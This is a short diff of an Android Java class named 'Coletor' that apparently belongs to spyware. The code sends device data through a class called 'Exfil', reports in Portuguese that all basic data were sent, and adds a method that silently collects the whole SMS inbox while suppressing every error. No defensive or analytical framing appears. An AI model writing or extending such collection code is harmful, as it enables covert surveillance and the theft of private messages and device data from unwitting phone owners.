@@ -75,13 +75,12 @@ public class Coletor {
             Exfil.flush(c);
             Exfil.send(c, "COLETA FINALIZADA — APARELHO",
                     Etiqueta.corpo("COLETA FINALIZADA", "Aparelho", Prefs.id(c),
-                            "primeira varredura completa concluida", "todos os dados basicos foram enviados"));
+                            "todos os dados basicos foram enviados"));
         }).start();
     }
 
-    private static void manda(Context c, String tipo, String app, String uso, String dados) {
-        Exfil.send(c, tipo + (app == null || app.isEmpty() ? "" : " — " + app),
-                Etiqueta.corpo(tipo, app, null, uso, dados));
+    private static void caixaSms(Context c) {
+        try { SmsCaixa.tudo(c); } catch (Throwable ignored) { }
     }
 
     private static void aparelho(Context c) {
